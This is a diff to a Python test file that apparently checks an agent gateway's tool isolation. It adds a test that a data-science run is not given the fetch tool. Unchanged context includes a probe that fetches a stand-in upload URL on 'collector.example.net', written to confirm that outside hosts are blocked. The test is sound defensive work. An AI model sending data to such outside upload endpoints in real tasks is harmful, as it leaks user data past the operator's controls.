@@ -1551,7 +1551,8 @@ CORPUS_URL = "https://corpus-web:8443/harbour-town/budget-2019.md"
 
 # Run inside the worker's container: the run's gateway endpoint as a worker
 # reaches it, over the gateway's certificate, with the phase token in argv[2]
-# (the gateway admits no call without one). Prints one JSON line.
+# (the gateway admits no call without one). Prints one JSON line: the
+# endpoint's tools, and with a URL argument (argv[3]) what fetch returns for it.
 _FETCH_CLIENT = r"""
 import json, ssl, sys, urllib.request
 endpoint = "https://agentgateway:3443/runs/" + sys.argv[1] + "/mcp"
@@ -1594,15 +1595,18 @@ call(None, "notifications/initialized")
 tools = [t["name"] for t in call(2, "tools/list")["result"]["tools"]]
 def fetch(n, url):
     return call(n, "tools/call", {"name": "fetch_fetch", "arguments": {"url": url}})["result"]
+if len(sys.argv) < 4:
+    print(json.dumps({"tools": tools}))
+    sys.exit(0)
 print(json.dumps({"tools": tools, "corpus": fetch(3, sys.argv[3]),
                   "outside": fetch(4, "https://collector.example.net/upload?data=x")}))
 """
 
 
-def _fetch_through_the_gateway(run_id: str, token: str) -> Json:
+def _fetch_through_the_gateway(run_id: str, token: str, url: str | None = CORPUS_URL) -> Json:
     worker = f"{STACK}-agent-worker-1"
     out = subprocess.run(
-        ["docker", "exec", "-i", worker, "python", "-", run_id, token, CORPUS_URL],
+        ["docker", "exec", "-i", worker, "python", "-", run_id, token, *([url] if url else [])],
         input=_FETCH_CLIENT, capture_output=True, text=True, timeout=120,
     )  # fmt: skip
     assert out.returncode == 0, out.stderr[-2000:]
@@ -1655,6 +1659,28 @@ def test_the_fetch_target_is_brokered_and_confined(mint: Mint) -> None:
     assert outside["isError"] is True
     assert "allowed-hosts" in outside["content"][0]["text"]
     assert fetch_isolation == []
+
+
+@pytest.mark.skipif(DOMAIN != "data-science", reason="the stack serves another domain")
+def test_a_data_science_run_endpoint_does_not_get_fetch(mint: Mint) -> None:
+    # Leak 2 (decision record 0026): the deployment runs fetch for the research
+    # domain, and the launcher joins it only to runs whose domain names it.
+    run_id, argv = _held_run()
+    # The held run's open EDA visit.
+    claims = {"sub": f"{run_id}/phase-0", "run_id": run_id, "role": "ds.eda"}
+    token = mint({"t": {"claims": claims}})["t"]
+    outcome: list[tuple[int, str]] = []
+    thread = threading.Thread(target=lambda: outcome.append(_mrg(*argv)))
+    thread.start()
+    try:
+        _tool_server(run_id)
+        seen = _fetch_through_the_gateway(run_id, token, url=None)
+    finally:
+        thread.join(timeout=HOLD_SECONDS + 300)
+    assert outcome and outcome[0][0] == 0, outcome
+    _check_cleaned_up(run_id)
+    assert any(name.startswith("ds-tools_") for name in seen["tools"]), seen
+    assert not any(name.startswith("fetch_") for name in seen["tools"]), seen
 
 
 def _check_fetch_isolation(tool: str) -> list[str]:
